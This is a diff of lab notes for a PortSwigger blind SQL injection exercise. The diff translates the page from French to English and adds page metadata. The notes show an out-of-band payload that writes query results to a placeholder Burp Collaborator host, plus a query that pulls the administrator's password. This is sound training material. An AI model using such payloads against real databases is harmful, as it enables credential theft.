@@ -1,16 +1,35 @@
 ---
+description: >-
+  SQL Injection Data Exfiltration via OOB Channel notes for PortSwigger Web Security Academy labs, including exploitation workflow, payload testing, Burp Suite validation, and remediation context.
 icon: database
+layout:
+  width: default
+  title:
+    visible: true
+  description:
+    visible: false
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: false
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
 ---
+# SQL Injection Data Exfiltration via OOB Channel
 
-# Exfiltration de données via canal OOB en injection SQL
-
-### Blind SQL injection with out-of-band data exfiltration
+### Blind SQL Injection with Out-of-band Data Exfiltration
 
 {% embed url="https://portswigger.net/web-security/sql-injection/blind/lab-out-of-band-data-exfiltration" %}
 
-Ce laboratoire contient une vulnérabilité d’injection SQL aveugle. L’application utilise un cookie de tracking pour l’analytics et exécute une requête SQL contenant la valeur du cookie soumis.\
-La requête SQL est exécutée de façon asynchrone et n’affecte pas la réponse de l’application. Toutefois, il est possible de déclencher des interactions hors-bande (out-of-band) avec un domaine externe.\
-La base de données contient une table distincte nommée `users`, avec des colonnes `username` et `password`. Il faut exploiter la vulnérabilité SQL aveugle pour découvrir le mot de passe de l’utilisateur `administrator`.
+This lab contains a blind SQL injection vulnerability. The application uses a tracking cookie for the analytics and executes an SQL query containing the value of the submitted cookie. \
+The SQL query is executed asynchronously and does not affect the application response. However, it is possible to trigger out-of-band interactions with an external domain. \
+The database contains a separate table named `users`, with `username` and `password` columns. You need to exploit the blind SQL vulnerability to discover the `administrator` user password.
 
 * Oracle
 
@@ -40,7 +59,7 @@ SELECT f();
 SELECT YOUR-QUERY-HERE INTO OUTFILE '\\\\BURP-COLLABORATOR-SUBDOMAIN\a'
 ```
 
-Récupérer le mot de passe de l’administrateur (`SELECT password FROM users WHERE username = 'administrator'`)
+Recover administrator password (`SELECT password FROM users WHERE username = 'administrator'`)
 
 {% code overflow="wrap" %}
 ```sql
